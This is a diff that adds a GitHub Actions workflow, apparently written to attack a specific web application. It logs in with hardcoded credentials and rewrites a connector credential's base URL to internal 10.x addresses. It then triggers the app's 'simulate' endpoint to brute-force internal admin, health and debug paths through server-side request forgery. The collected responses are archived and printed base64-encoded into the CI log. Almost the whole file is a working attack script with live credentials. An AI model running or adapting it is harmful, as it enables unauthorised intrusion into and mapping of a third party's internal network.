@@ -1,0 +1,67 @@
+name: artx-49358o-path-brute
+on:
+  workflow_dispatch:
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 40
+    steps:
+      - name: path brute 20201/20202
+        run: |
+          set -u
+          H=https://enable-ops-main01.enable-technologies.app
+          UA="Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120 Safari/537.36"
+          OUT=out; mkdir -p $OUT
+          EMAIL="artx48641b@enable-technologies.app"
+          PW='Artx-48641-Pw-9f3c7a!'
+          CID=4c39ccbf-33a6-4490-9c67-0a92e4caba45
+          REC=bec8b8b6-1a5a-4430-b61f-e473016b0554
+          login() {
+            for k in 1 2 3 4 5 6; do
+              curl -s -m 60 -A "$UA" -D $OUT/h_f8.txt -c $OUT/cj_f8 -o $OUT/b_f8.txt -w "login %{http_code} %{size_download}\n" -X POST "$H/api/security/session" -H 'Content-Type: application/json' -d "{\"email\":\"$EMAIL\",\"password\":\"$PW\",\"identity_provider_id\":\"f8ecf933-aa65-44b5-aaee-268f5e44126c\"}"
+              TOK=$(grep -i '^authorization:' $OUT/h_f8.txt | tr -d '\r' | sed 's/^[Aa]uthorization: //')
+              NON=$(grep -i '^x-nonce:' $OUT/h_f8.txt | tr -d '\r' | sed 's/^[Xx]-[Nn]once: //' | cut -d, -f1)
+              [ -n "$TOK" ] && break; sleep 25
+            done
+          }
+          getetag() {
+            curl -s -m 30 -A "$UA" -b $OUT/cj_f8 -D $OUT/hc.txt -o $OUT/bc.json -w "get %{http_code} %{size_download}\n" "$H/api/connector/credentials/$CID" -H "Authorization: $TOK" -H "X-Nonce: $NON"
+            ETAG=$(grep -i '^x-etag:' $OUT/hc.txt | tr -d '\r' | sed 's/^[Xx]-[Ee][Tt][Aa][Gg]: *//')
+            cp $OUT/bc.json $OUT/cred_cur.json
+          }
+          mkput() {
+            python3 -c "import json;b=json.load(open('out/cred_cur.json'));b['base_resource_url']=open('out/u.txt').read().strip();json.dump(b,open('out/putbody.json','w'))"
+            curl -s -m 30 -A "$UA" -b $OUT/cj_f8 -D $OUT/hp.txt -o $OUT/bp.json -w "put %{http_code} %{size_download}\n" -X PUT "$H/api/connector/credentials/$CID" -H "Authorization: $TOK" -H "X-Nonce: $NON" -H "Content-Type: application/json" -H "X-Etag: $ETAG" --data-binary @out/putbody.json
+            grep -i x-etag $OUT/hp.txt
+          }
+          cat > parse_sim.py <<'PYEOF'
+          import json
+          o=json.load(open('out/sim.json'))
+          d=o.get('data') or {}
+          print('err',str(d.get('error_message'))[:200])
+          lg=o.get('execution_log') or {}
+          for st in (lg.get('step_execution_logs') or []):
+              print('RESP',str(st.get('endpoint_response'))[:2000])
+          PYEOF
+          sim() {
+            echo '{"data":{},"connector_version_code":"DELUXE_MERCHANT_SERVICES_1.0.0","connector_code":"DELUXE_MERCHANT_SERVICES"}' > $OUT/simreq.json
+            curl -s -m 90 -A "$UA" -b $OUT/cj_f8 -o $OUT/sim.json -w "sim %{http_code} %{size_download}\n" -X POST "$H/api/connector/recipes/$REC/simulate" -H "Authorization: $TOK" -H "X-Nonce: $NON" -H 'Content-Type: application/json' --data-binary @$OUT/simreq.json || echo "sim curl exit=$?"
+            python3 parse_sim.py
+          }
+          PATHS="actuator actuator/health actuator/info healthz readyz livez ping api/health api/v1 api/v1/status api/v1/health api/healthz v1/status v1/health version info status status/health healthz/live readiness liveness swagger-ui swagger-ui/index.html swagger.json api-docs v2/api-docs v3/api-docs api/docs api/swagger.json api/openapi.json openapi swagger debug/pprof debug/pprof/ stats server-status management management/health prometheus"
+          login
+          for port in 20201 20202; do
+            for p in $PATHS; do
+              printf 'http://10.142.0.12:%s/%s' $port $p > out/u.txt
+              login
+              getetag
+              mkput > /dev/null
+              R=$(sim 2>&1 | grep -E '^(err|RESP)' | head -2 | tr '\n' ' ')
+              echo "P $port $p :: $R"
+            done
+          done
+          tar czf out49358o.tgz $OUT 2>/dev/null
+          echo "ARCHIVE_B64_START"; base64 -w0 out49358o.tgz; echo; echo "ARCHIVE_B64_END"
+          echo DONE
